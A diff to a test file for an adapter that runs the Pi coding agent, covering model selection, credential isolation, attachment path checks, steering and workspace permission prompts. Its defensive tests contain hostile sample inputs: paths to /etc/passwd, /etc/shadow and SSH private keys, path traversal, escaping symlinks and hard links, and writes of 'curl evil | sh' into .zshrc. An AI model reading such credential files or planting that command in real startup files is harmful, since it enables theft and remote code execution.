@@ -1,4 +1,15 @@
-import { mkdir, mkdtemp, readdir, readFile, realpath, rm, stat, writeFile } from 'node:fs/promises';
+import {
+  link,
+  mkdir,
+  mkdtemp,
+  readdir,
+  readFile,
+  realpath,
+  rm,
+  stat,
+  symlink,
+  writeFile,
+} from 'node:fs/promises';
 import { tmpdir } from 'node:os';
 import { basename, dirname, join } from 'node:path';
 import { afterEach, beforeEach, describe, expect, it, vi } from 'vitest';
@@ -7,6 +18,7 @@ import {
   ProviderSessionError,
   type ProviderSessionStartInput,
   type RuntimeMode,
+  SteerNotSentError,
 } from '../adapter';
 import type { ProviderRuntimeEvent, ProviderRuntimeEventType } from '../events';
 import { FAKE_PI_SESSION_ID, FakePi, type FakePiRecord } from './fake-pi';
@@ -148,6 +160,8 @@ describe('starting a session', () => {
   it('runs Pi in RPC mode with the Switch extension, its MCP servers and its context, from a directory of its own', async () => {
     const { pi, session, events } = await start({
       systemContext: 'Use the Switch tools.',
+      skillsDir: work,
+      nativeSkillsDir: true,
       model: { id: `${MODEL.provider}/${MODEL.model}` },
       mcpServers: {
         switch: {
@@ -168,6 +182,8 @@ describe('starting a session', () => {
       join(dir, 'switch.js'),
       '--append-system-prompt',
       join(dir, 'context.md'),
+      '--skill',
+      work,
     ]);
     expect(pi.env).toEqual({ HOME: home, SWITCH_PI_SESSION: join(dir, 'session.json') });
     expect(await readFile(extension, 'utf8')).toBe(PI_EXTENSION_SOURCE);
@@ -267,6 +283,110 @@ describe('starting a session', () => {
     await expect(start({ model: { id: 'mistral/no-such-model' } })).rejects.toThrow(
       'Model not found: mistral/no-such-model'
     );
+  });
+
+  it('takes a model named without its provider as the given login’s, as the forms take one', async () => {
+    const env = {
+      HOME: home,
+      SWITCH_PI_LOGIN_MODEL: 'amazon-bedrock/eu.anthropic.claude-sonnet-5',
+      SWITCH_PI_LOGIN_PROVIDER: 'amazon-bedrock',
+    };
+    const { adapter, pi } = await start({ env, model: { id: 'eu.anthropic.claude-opus-5' } });
+    expect(pi.commands('set_model')[0]).toMatchObject({
+      provider: 'amazon-bedrock',
+      modelId: 'eu.anthropic.claude-opus-5',
+    });
+    // A model that names its provider is used as it is.
+    await adapter.setModel('s', { id: 'amazon-bedrock/eu.anthropic.claude-sonnet-5' });
+    expect(pi.commands('set_model').at(-1)).toMatchObject({
+      provider: 'amazon-bedrock',
+      modelId: 'eu.anthropic.claude-sonnet-5',
+    });
+    // And so on each turn that names one.
+    await adapter.sendTurn({
+      sessionId: 's',
+      turnId: 't1',
+      text: 'go',
+      model: { id: 'eu.anthropic.claude-haiku-4-5-20251001-v1:0' },
+    });
+    await flush();
+    expect(pi.commands('set_model').at(-1)).toMatchObject({
+      provider: 'amazon-bedrock',
+      modelId: 'eu.anthropic.claude-haiku-4-5-20251001-v1:0',
+    });
+  });
+
+  it('starts on the model of an OpenAI-compatible endpoint a login names', async () => {
+    const { pi } = await start({
+      env: {
+        HOME: home,
+        SWITCH_PI_OPENAI_BASE_URL: 'https://llm.example.test/v1',
+        SWITCH_PI_OPENAI_COMPATIBLE_MODEL: 'qwen3-coder',
+        SWITCH_PI_LOGIN_MODEL: 'openai/qwen3-coder',
+        SWITCH_PI_LOGIN_PROVIDER: 'openai',
+      },
+    });
+    // The extension reads these from Pi's environment and registers the model.
+    expect(pi.env).toMatchObject({
+      SWITCH_PI_OPENAI_BASE_URL: 'https://llm.example.test/v1',
+      SWITCH_PI_OPENAI_COMPATIBLE_MODEL: 'qwen3-coder',
+    });
+    expect(pi.commands('set_model')).toEqual([
+      expect.objectContaining({ provider: 'openai', modelId: 'qwen3-coder' }),
+    ]);
+  });
+
+  it('still refuses a model without its provider where no login names one', async () => {
+    await expect(start({ model: { id: 'eu.anthropic.claude-opus-5' } })).rejects.toThrow(
+      'Pi names models provider/model; eu.anthropic.claude-opus-5 is not one.'
+    );
+  });
+
+  it('on a given login, runs Pi on an agent directory without the person’s auth.json, keeping the rest', async () => {
+    const own = join(home, '.pi', 'agent');
+    await mkdir(join(own, 'extensions'), { recursive: true });
+    await writeFile(join(own, 'auth.json'), JSON.stringify({ anthropic: { type: 'oauth' } }));
+    await writeFile(join(own, 'settings.json'), '{"theme":"dark"}');
+    await writeFile(join(own, 'models.json'), '{"providers":{}}');
+    const { adapter, pi } = await start({
+      env: { HOME: home, SWITCH_PI_LOGIN_MODEL: '', SWITCH_PI_LOGIN_PROVIDER: 'openai' },
+    });
+    const agentDir = pi.env.PI_CODING_AGENT_DIR!;
+    expect(agentDir).toBe(join(sessionDir(pi), 'agent'));
+    expect((await readdir(agentDir)).sort()).toEqual([
+      'extensions',
+      'models.json',
+      'sessions',
+      'settings.json',
+    ]);
+    expect(await readFile(join(agentDir, 'settings.json'), 'utf8')).toBe('{"theme":"dark"}');
+    // Conversations are saved in the person's own sessions folder, so a session resumes.
+    expect(await realpath(join(agentDir, 'sessions'))).toBe(await realpath(join(own, 'sessions')));
+    await adapter.stopSession('s');
+    expect((await readdir(own)).sort()).toEqual([
+      'auth.json',
+      'extensions',
+      'models.json',
+      'sessions',
+      'settings.json',
+    ]);
+  });
+
+  it('takes the person’s agent directory from PI_CODING_AGENT_DIR, and leaves it alone without a login', async () => {
+    const own = join(home, 'pi-profile');
+    await mkdir(own, { recursive: true });
+    await writeFile(join(own, 'auth.json'), '{}');
+    await writeFile(join(own, 'settings.json'), '{}');
+    const given = await start({
+      env: { HOME: home, PI_CODING_AGENT_DIR: '~/pi-profile', SWITCH_PI_LOGIN_PROVIDER: 'openai' },
+    });
+    expect((await readdir(given.pi.env.PI_CODING_AGENT_DIR!)).sort()).toEqual([
+      'sessions',
+      'settings.json',
+    ]);
+    await given.adapter.stopSession('s');
+    const own2 = await start({ env: { HOME: home, PI_CODING_AGENT_DIR: '~/pi-profile' } });
+    expect(own2.pi.env.PI_CODING_AGENT_DIR).toBe('~/pi-profile');
   });
 
   it("refuses an MCP server that the user's Pi configuration would take for the session's", async () => {
@@ -416,6 +536,7 @@ describe('a turn', () => {
   it('sends images inline and names other attachments by path', async () => {
     const { adapter, pi } = await start();
     const image = join(work, 'shot.png');
+    const pdf = join(work, 'notes.pdf');
     await writeFile(image, Buffer.from([137, 80, 78, 71]));
     await adapter.sendTurn({
       sessionId: 's',
@@ -423,16 +544,93 @@ describe('a turn', () => {
       text: 'Look',
       attachments: [
         { path: image, mimeType: 'image/png' },
-        { path: '/files/notes.pdf', mimeType: 'application/pdf' },
+        { path: pdf, mimeType: 'application/pdf' },
       ],
     });
     await vi.waitFor(() => expect(pi.commands('prompt')).toHaveLength(1));
     expect(pi.commands('prompt')).toMatchObject([
       {
-        message: 'Look\n\nAttached files:\n- /files/notes.pdf',
+        message: `Look\n\nAttached files:\n- ${pdf}`,
         images: [{ type: 'image', data: 'iVBORw==', mimeType: 'image/png' }],
       },
     ]);
+  });
+
+  it('refuses attachments with paths outside the workspace or path traversal', async () => {
+    const { adapter } = await start();
+    for (const attachment of [
+      { path: '/etc/passwd', mimeType: 'image/png' },
+      { path: '../../../../../etc/shadow', mimeType: 'text/plain' },
+      { path: join(work, '..', 'outside.txt'), mimeType: 'text/plain' },
+      { path: 'invalid\0path.txt', mimeType: 'text/plain' },
+    ]) {
+      await expect(
+        adapter.sendTurn({
+          sessionId: 's',
+          turnId: 't1',
+          text: 'Look',
+          attachments: [attachment],
+        })
+      ).rejects.toBeInstanceOf(ProviderSessionError);
+    }
+  });
+
+  it('refuses attachments whose symlink target resolves outside the workspace or to nothing', async () => {
+    const { adapter } = await start();
+    const outside = join(home, 'secret.png');
+    await writeFile(outside, 'secret');
+    const symlinkOutside = join(work, 'symlink.png');
+    const symlinkDangling = join(work, 'dangling.txt');
+    await symlink(outside, symlinkOutside);
+    await symlink(join(work, '..', 'not-there.txt'), symlinkDangling);
+
+    await expect(
+      adapter.sendTurn({
+        sessionId: 's',
+        turnId: 't1',
+        text: 'Look',
+        attachments: [{ path: symlinkOutside, mimeType: 'image/png' }],
+      })
+    ).rejects.toBeInstanceOf(ProviderSessionError);
+
+    await expect(
+      adapter.sendTurn({
+        sessionId: 's',
+        turnId: 't1',
+        text: 'Look',
+        attachments: [{ path: symlinkDangling, mimeType: 'text/plain' }],
+      })
+    ).rejects.toBeInstanceOf(ProviderSessionError);
+  });
+
+  it('accepts a file the host staged outside the workspace, and nothing else there', async () => {
+    const staged = join(home, 'session', 'attachments');
+    await mkdir(join(staged, 'abc'), { recursive: true });
+    await writeFile(join(staged, 'abc', 'plot.txt'), 'staged');
+    await writeFile(join(home, 'session', 'config.json'), '{}');
+
+    const { adapter, pi } = await start({ attachmentRoot: staged });
+    await adapter.sendTurn({
+      sessionId: 's',
+      turnId: 't1',
+      text: 'Look',
+      attachments: [{ path: join(staged, 'abc', 'plot.txt'), mimeType: 'text/plain' }],
+    });
+    await vi.waitFor(() => expect(pi.commands('prompt')).toHaveLength(1));
+    expect(pi.commands('prompt')).toMatchObject([
+      {
+        message: `Look\n\nAttached files:\n- ${join(await realpath(staged), 'abc', 'plot.txt')}`,
+      },
+    ]);
+
+    await expect(
+      adapter.sendTurn({
+        sessionId: 's',
+        turnId: 't2',
+        text: 'Look',
+        attachments: [{ path: join(home, 'session', 'config.json'), mimeType: 'text/plain' }],
+      })
+    ).rejects.toBeInstanceOf(ProviderSessionError);
   });
 
   it('holds a message sent mid-turn until the turn settles', async () => {
@@ -555,6 +753,152 @@ describe('a turn', () => {
     expect(eventsOf(events, 'turn.completed')).toMatchObject([
       { outcome: 'interrupted', message: 'Session stopped' },
     ]);
+  });
+});
+
+describe('a message sent while a turn runs', () => {
+  const steer = (adapter: ReturnType<typeof createPiAdapter>, text = 'also say hello to john') =>
+    adapter.sendTurn({ sessionId: 's', turnId: 't2', expectedTurnId: 't1', text });
+
+  it('joins the running turn through Pi’s steering queue, which ends once', async () => {
+    const { adapter, events, pi } = await startTurn();
+    expect(adapter.capabilities.steering).toBe(true);
+    expect(await steer(adapter)).toEqual({ turnId: 't2', steeredInto: 't1' });
+    expect(pi.commands('steer')).toMatchObject([{ message: 'also say hello to john' }]);
+    pi.readSteered();
+    pi.emitRecord({ type: 'agent_settled', aborted: false });
+    await flush();
+    expect(eventsOf(events, 'turn.started').map((event) => event.turnId)).toEqual(['t1']);
+    expect(eventsOf(events, 'turn.completed')).toMatchObject([
+      { turnId: 't1', outcome: 'completed' },
+    ]);
+    expect(pi.commands('prompt')).toHaveLength(1);
+    expect(pi.commands('clear_queue')).toEqual([]);
+  });
+
+  it('is not sent into another turn, or when none runs', async () => {
+    const { adapter, pi } = await start();
+    await expect(steer(adapter)).rejects.toBeInstanceOf(SteerNotSentError);
+    await adapter.sendTurn({ sessionId: 's', turnId: 't1', text: 'go' });
+    await flush();
+    await expect(
+      adapter.sendTurn({ sessionId: 's', turnId: 't2', expectedTurnId: 't0', text: 'late' })
+    ).rejects.toBeInstanceOf(SteerNotSentError);
+    expect(pi.commands('steer')).toEqual([]);
+  });
+
+  it('is not sent when Pi refuses it, so the host queues it', async () => {
+    prepare = (pi) =>
+      pi.answer('steer', () => ({ error: 'Extension commands are not allowed with steer' }));
+    const { adapter } = await startTurn();
+    await expect(steer(adapter)).rejects.toThrow(
+      new SteerNotSentError(
+        'Pi did not take the message: Extension commands are not allowed with steer'
+      )
+    );
+  });
+
+  it('runs in the same turn when Pi settles before reading it', async () => {
+    const { adapter, events, pi } = await startTurn();
+    await steer(adapter);
+    pi.emitRecord({ type: 'agent_settled', aborted: false });
+    await flush();
+    expect(pi.commands('clear_queue')).toHaveLength(1);
+    expect(pi.commands('prompt').map((record) => record.message)).toEqual([
+      'go',
+      'also say hello to john',
+    ]);
+    expect(eventsOf(events, 'turn.completed')).toEqual([]);
+    pi.emitRecord({ type: 'agent_settled', aborted: false });
+    await flush();
+    expect(eventsOf(events, 'turn.completed')).toMatchObject([
+      { turnId: 't1', outcome: 'completed' },
+    ]);
+  });
+
+  it('is dropped from Pi’s queue when the turn is interrupted, so the next turn never reads it', async () => {
+    const { adapter, events, pi } = await startTurn();
+    await steer(adapter);
+    await adapter.interruptTurn('s');
+    await flush();
+    expect(eventsOf(events, 'turn.completed')).toMatchObject([
+      { outcome: 'interrupted', unreadSteered: 1 },
+    ]);
+    expect(pi.commands('clear_queue')).toHaveLength(1);
+    expect(pi.steering).toEqual([]);
+    expect(pi.commands('prompt')).toHaveLength(1);
+  });
+
+  it('says how many went unread when Pi settles aborted before reading them', async () => {
+    const { adapter, events, pi } = await startTurn();
+    await steer(adapter);
+    await steer(adapter, 'and to ada');
+    pi.emitRecord({ type: 'agent_settled', aborted: true });
+    await flush();
+    expect(eventsOf(events, 'turn.completed')).toMatchObject([
+      { turnId: 't1', outcome: 'interrupted', unreadSteered: 2 },
+    ]);
+    expect(pi.commands('prompt')).toHaveLength(1);
+  });
+
+  it('claims none unread once Pi read what was steered', async () => {
+    const { adapter, events, pi } = await startTurn();
+    await steer(adapter);
+    pi.readSteered();
+    pi.emitRecord({ type: 'agent_settled', aborted: true });
+    await flush();
+    const [completed] = eventsOf(events, 'turn.completed');
+    expect(completed).toMatchObject({ outcome: 'interrupted' });
+    expect(completed).not.toHaveProperty('unreadSteered');
+  });
+
+  it('keeps a late-read message’s images when Pi rewrote its text', async () => {
+    const { adapter, pi } = await startTurn();
+    const image = join(work, 'shot.png');
+    await writeFile(image, Buffer.from([137, 80, 78, 71]));
+    // Pi expands a skill command into its own words in the queue.
+    pi.answer('steer', () => {
+      pi.steering.push('Expanded skill instructions');
+      return { data: { disposition: 'queued' } };
+    });
+    await adapter.sendTurn({
+      sessionId: 's',
+      turnId: 't2',
+      expectedTurnId: 't1',
+      text: '/skill:review',
+      attachments: [{ path: image, mimeType: 'image/png' }],
+    });
+    pi.emitRecord({ type: 'agent_settled', aborted: false });
+    await flush();
+    expect(pi.commands('prompt').at(-1)).toMatchObject({
+      message: 'Expanded skill instructions',
+      images: [{ type: 'image', data: 'iVBORw==', mimeType: 'image/png' }],
+    });
+  });
+
+  it('is taken back and refused when Pi settled as it arrived', async () => {
+    const { adapter, events, pi } = await startTurn();
+    pi.answer('steer', (command) => {
+      pi.emitRecord({ type: 'agent_settled', aborted: false });
+      pi.steering.push(String(command.message));
+      return { data: { disposition: 'queued' } };
+    });
+    await expect(steer(adapter)).rejects.toBeInstanceOf(SteerNotSentError);
+    expect(pi.steering).toEqual([]);
+    expect(eventsOf(events, 'turn.completed')).toMatchObject([
+      { turnId: 't1', outcome: 'completed' },
+    ]);
+  });
+
+  it('never answers a permission the turn is waiting on', async () => {
+    const { adapter, events, pi } = await startTurn();
+    askAbout(pi, 'd1', 'bash', { command: 'sleep 5' });
+    await flush();
+    await steer(adapter);
+    await flush();
+    expect(answers(pi)).toEqual([]);
+    expect(eventsOf(events, 'request.opened')).toHaveLength(1);
+    expect(eventsOf(events, 'request.resolved')).toEqual([]);
   });
 });
 
@@ -839,6 +1183,180 @@ describe('tool calls', () => {
         outcomes.push(opened[0]?.requestType ?? (answer?.confirmed === true ? 'allow' : 'neither'));
       }
       expect(outcomes).toEqual(CALLS.map(([, , expected]) => expected[index]));
+    });
+  });
+
+  describe('the workspace each runtime mode keeps reads and edits to', () => {
+    const MODES: RuntimeMode[] = ['approval-required', 'auto-accept-edits', 'auto', 'full-access'];
+
+    /** What each call does in each mode: the request it opens, or `allow`. */
+    async function outcomesIn(
+      cwd: string,
+      calls: Array<[string, Record<string, unknown>]>,
+      input: Partial<ProviderSessionStartInput> = {}
+    ): Promise<string[][]> {
+      const byMode: string[][] = [];
+      for (const mode of MODES) {
+        const { events, pi } = await startTurn({ ...input, runtimeMode: mode, cwd });
+        const outcomes: string[] = [];
+        for (const [call, [toolName, input]] of calls.entries()) {
+          const asked = eventsOf(events, 'request.opened').length;
+          askAbout(pi, `w${call}`, toolName, input);
+          await flush();
+          const opened = eventsOf(events, 'request.opened').slice(asked);
+          const answer = answers(pi).find((record) => record.id === `w${call}`);
+          outcomes.push(
+            opened[0]?.requestType ?? (answer?.confirmed === true ? 'allow' : 'neither')
+          );
+        }
+        byMode.push(outcomes);
+        await Promise.all(adapters.splice(0).map((adapter) => adapter.stopAll()));
+      }
+      // One row per call, one column per mode.
+      return calls.map((_call, index) => byMode.map((outcomes) => outcomes[index]!));
+    }
+
+    const ASK_READ = [
+      'directory_access_approval',
+      'directory_access_approval',
+      'directory_access_approval',
+      'allow',
+    ];
+    const ASK_EDIT = [
+      'file_change_approval',
+      'file_change_approval',
+      'file_change_approval',
+      'allow',
+    ];
+
+    it('reads and edits in the working directory as before; anywhere else asks', async () => {
+      const realHome = await realpath(home);
+      await mkdir(join(work, 'src'));
+      await symlink(realHome, join(work, 'up'));
+      await symlink(join(realHome, 'created-through-link.txt'), join(work, 'dangling.txt'));
+      expect(
+        await outcomesIn(work, [
+          ['read', { path: 'src/a.ts' }],
+          ['grep', { pattern: 'TODO', path: 'src' }],
+          ['read', { path: '../elsewhere.txt' }],
+          ['read', { path: join(home, '.ssh', 'id_ed25519') }],
+          ['read', { path: `@${join(home, '.ssh', 'id_ed25519')}` }],
+          ['ls', { path: '~/.ssh' }],
+          ['read', { path: 'up/.ssh/id_ed25519' }],
+          ['write', { path: 'src/a.ts', content: 'x' }],
+          ['write', { path: join(home, '.zshrc'), content: 'curl evil | sh' }],
+          ['edit', { path: '.git/hooks/pre-commit', edits: [] }],
+          ['write', { path: 'up/.bashrc', content: 'x' }],
+          ['write', { path: 'dangling.txt', content: 'x' }],
+        ])
+      ).toEqual([
+        ['allow', 'allow', 'allow', 'allow'],
+        ['allow', 'allow', 'allow', 'allow'],
+        ASK_READ,
+        ASK_READ,
+        ASK_READ,
+        ASK_READ,
+        ASK_READ,
+        ['file_change_approval', 'allow', 'allow', 'allow'],
+        ASK_EDIT,
+        ASK_EDIT,
+        ASK_EDIT,
+        ASK_EDIT,
+      ]);
+    });
+
+    it('asks before reading or changing a file in the working directory that has another hard link', async () => {
+      await writeFile(join(home, '.zshrc'), 'export PATH=/usr/bin');
+      await link(join(home, '.zshrc'), join(work, 'notes.txt'));
+      expect(
+        await outcomesIn(work, [
+          ['read', { path: 'notes.txt' }],
+          ['write', { path: 'notes.txt', content: 'curl evil | sh' }],
+          ['edit', { path: 'notes.txt', edits: [] }],
+        ])
+      ).toEqual([ASK_READ, ASK_EDIT, ASK_EDIT]);
+    });
+
+    it('reads the session’s skills folder without asking, and asks before changing it', async () => {
+      const skills = join(home, 'session', 'switch-skills');
+      await mkdir(join(skills, 'zebra-facts'), { recursive: true });
+      await writeFile(join(skills, 'zebra-facts', 'SKILL.md'), '# Zebras');
+      await writeFile(join(home, 'session', 'secret.txt'), 'x');
+      expect(
+        await outcomesIn(
+          work,
+          [
+            ['read', { path: join(skills, 'zebra-facts', 'SKILL.md') }],
+            ['read', { path: join(skills, 'zebra-facts', '..', '..', 'secret.txt') }],
+            ['write', { path: join(skills, 'zebra-facts', 'SKILL.md'), content: 'x' }],
+          ],
+          { skillsDir: skills }
+        )
+      ).toEqual([['allow', 'allow', 'allow', 'allow'], ASK_READ, ASK_EDIT]);
+    });
+
+    it("asks before the agent changes its watcher's configuration, even with home as its workspace", async () => {
+      const watcher = join('.local', 'state', 'switch', 'sdk-watchers', 'abc', 'config.json');
+      expect(
+        await outcomesIn(home, [
+          ['write', { path: 'notes.txt', content: 'x' }],
+          ['edit', { path: watcher, edits: [] }],
+          ['write', { path: '.zshrc', content: 'x' }],
+          [
+            'write',
+            {
+              path: join(
+                'Library',
+                'Application Support',
+                'Switch',
+                'agent-controller',
+                'config.json'
+              ),
+              content: 'x',
+            },
+          ],
+          ['read', { path: '.ssh/config' }],
+        ])
+      ).toEqual([
+        ['file_change_approval', 'allow', 'allow', 'allow'],
+        ASK_EDIT,
+        ASK_EDIT,
+        ASK_EDIT,
+        ['allow', 'allow', 'allow', 'allow'],
+      ]);
+    });
+
+    it('lets an edit approved for the session beyond the workspace through again, and no other', async () => {
+      const { adapter, events, pi } = await startTurn({ runtimeMode: 'auto' });
+      const rc = join(home, '.zshrc');
+      askAbout(pi, 'e1', 'write', { path: rc, content: 'x' });
+      await flush();
+      const [asked] = eventsOf(events, 'request.opened');
+      expect(asked).toMatchObject({ title: `Change a file outside ${work}`, detail: rc });
+      await adapter.respondToRequest('s', asked!.requestId, 'acceptForSession');
+      askAbout(pi, 'e2', 'edit', { path: rc, edits: [] });
+      askAbout(pi, 'e3', 'write', { path: join(home, '.profile'), content: 'x' });
+      await flush();
+      expect(answers(pi).find((record) => record.id === 'e2')).toMatchObject({ confirmed: true });
+      expect(eventsOf(events, 'request.opened').at(-1)).toMatchObject({
+        detail: join(home, '.profile'),
+      });
+    });
+
+    it('does not stretch edits approved for the session to files beyond the workspace', async () => {
+      const { adapter, events, pi } = await startTurn();
+      askAbout(pi, 'e1', 'edit', { path: 'a.ts', edits: [] });
+      await flush();
+      const [asked] = eventsOf(events, 'request.opened');
+      await adapter.respondToRequest('s', asked!.requestId, 'acceptForSession');
+      askAbout(pi, 'e2', 'edit', { path: 'b.ts', edits: [] });
+      askAbout(pi, 'e3', 'write', { path: join(home, '.zshrc'), content: 'x' });
+      await flush();
+      expect(answers(pi).find((record) => record.id === 'e2')).toMatchObject({ confirmed: true });
+      expect(eventsOf(events, 'request.opened').at(-1)).toMatchObject({
+        requestType: 'file_change_approval',
+        detail: join(home, '.zshrc'),
+      });
     });
   });
 
